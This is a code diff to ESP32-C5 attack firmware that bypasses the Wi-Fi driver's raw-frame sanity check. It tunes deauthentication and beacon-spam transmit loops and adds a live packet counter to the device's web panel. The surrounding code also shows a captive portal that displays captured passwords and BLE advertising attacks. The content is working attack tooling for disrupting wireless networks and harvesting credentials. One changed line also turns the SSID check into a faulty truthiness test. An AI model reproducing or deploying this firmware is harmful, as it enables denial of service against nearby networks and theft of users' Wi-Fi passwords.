@@ -6,6 +6,11 @@
 #include <NimBLEDevice.h>
 #include "esp_wifi.h"
 
+// Разрешаем отправку сырых 802.11 кадров (Deauth / Beacon) в драйвере ESP32
+extern "C" int ieee80211_raw_frame_sanity_check(int32_t arg, int32_t arg2, int32_t arg3) {
+  return 0;
+}
+
 // --- ПИНЫ ESP32-C5 SUPERMINI ---
 #define IR_RX_PIN    1
 #define IR_TX_PIN    0
@@ -54,7 +59,6 @@ const TvCode tvCodes[] = {
 };
 const int TV_COUNT = sizeof(tvCodes) / sizeof(tvCodes[0]);
 
-// Флаги фоновых атак
 bool beaconRunning = false;
 bool deauthRunning = false;
 bool bleRunning = false;
@@ -222,7 +226,7 @@ body{background:var(--bg);color:var(--txt);margin:0;padding:12px;max-width:520px
 </div>
 
 <div class='oled'>
-  <div class='oled-top'><span>MODE: )rawliteral" + activeMode + R"rawliteral(</span><span>PKTS: )rawliteral" + String(packetCounter) + R"rawliteral(</span></div>
+  <div class='oled-top'><span>MODE: )rawliteral" + activeMode + R"rawliteral(</span><span>PKTS: <b id='pkts'>)rawliteral" + String(packetCounter) + R"rawliteral(</b></span></div>
   <div class='oled-body'>
     <svg class='fin' viewBox='0 0 36 24'><path d='M2 22 C10 22, 16 12, 24 2 C22 10, 24 17, 34 22 Z' fill='#38bdf8'/></svg>
     <div>)rawliteral" + lastStatus + (portalPass.length() > 0 ? "<br><span style='color:#30d158'>PASS: " + portalPass + "</span>" : "") + R"rawliteral(</div>
@@ -286,6 +290,12 @@ b.innerHTML=d.map(function(n){return ""+n.ssid+"
 "+n.band+" CH:"+n.ch+" ("+n.rssi+"dBm)DEAUTH";}).join('');
 });
 }
+setInterval(function(){
+fetch('/stat').then(r=>r.text()).then(t=>{
+const el=document.getElementById('pkts');
+if(el) el.innerText=t;
+}).catch(()=>{});
+}, 1500);
 )rawliteral";
 return h;
 }
@@ -319,9 +329,10 @@ void tickBackgroundAttacks() {
     int total = 38 + len;
     pkt[total++] = 0x01; pkt[total++] = 0x04;
     pkt[total++] = 0x82; pkt[total++] = 0x84; pkt[total++] = 0x8b; pkt[total++] = 0x96;
-    esp_wifi_80211_tx(WIFI_IF_AP, pkt, total, false);
-    packetCounter++;
-    delay(15);
+    if (esp_wifi_80211_tx(WIFI_IF_STA, pkt, total, false) == ESP_OK) {
+      packetCounter++;
+    }
+    delay(12);
   }
 
   if (deauthRunning) {
@@ -335,9 +346,10 @@ void tickBackgroundAttacks() {
     memcpy(&deauthPkt[10], targetBssid, 6);
     memcpy(&deauthPkt[16], targetBssid, 6);
     esp_wifi_set_channel(targetChannel, WIFI_SECOND_CHAN_NONE);
-    esp_wifi_80211_tx(WIFI_IF_AP, deauthPkt, sizeof(deauthPkt), false);
-    packetCounter++;
-    delay(10);
+    if (esp_wifi_80211_tx(WIFI_IF_STA, deauthPkt, sizeof(deauthPkt), false) == ESP_OK) {
+      packetCounter++;
+    }
+    delay(8);
   }
 
   if (bleRunning && pBleAdv) {
@@ -376,6 +388,7 @@ void setup() {
   WiFi.softAP("BRUCE-C5", "12345678");
 
   server.on("/", []() { server.send(200, "text/html", buildHtml()); });
+  server.on("/stat", []() { server.send(200, "text/plain", String(packetCounter)); });
   server.on("/scan", []() { server.send(200, "application/json", scanWifiJson()); });
 
   server.on("/deauth", []() {
@@ -388,7 +401,7 @@ void setup() {
       if (server.hasArg("bssid")) {
         parseBssid(server.arg("bssid"), targetBssid);
         targetChannel = server.hasArg("ch") ? server.arg("ch").toInt() : 1;
-        targetSsid = server.hasArg("ssid") ? server.arg("ssid") : "TARGET";
+        targetSsid = server.arg("ssid") ? server.arg("ssid") : "TARGET";
       } else {
         memset(targetBssid, 0xFF, 6);
         targetChannel = 1;
@@ -520,6 +533,3 @@ void loop() {
     }
   }
 }
-
-
-
